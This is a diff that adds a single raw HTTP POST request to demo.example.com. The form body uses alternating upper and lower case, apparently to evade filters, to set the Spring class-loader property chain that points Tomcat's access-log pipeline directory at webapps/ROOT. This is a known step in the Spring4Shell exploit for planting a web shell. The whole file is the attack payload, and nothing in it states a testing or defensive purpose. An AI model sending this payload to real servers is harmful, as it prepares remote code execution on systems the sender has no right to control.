@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 92
+Connection: close
+
+file=cLaSs.MoDuLe.ClAsSlOaDeR.rEsOuRcEs.CoNtExT.pArEnT.pIpElInE.fIrSt.DiReCtOrY=wEbApPs/RoOt
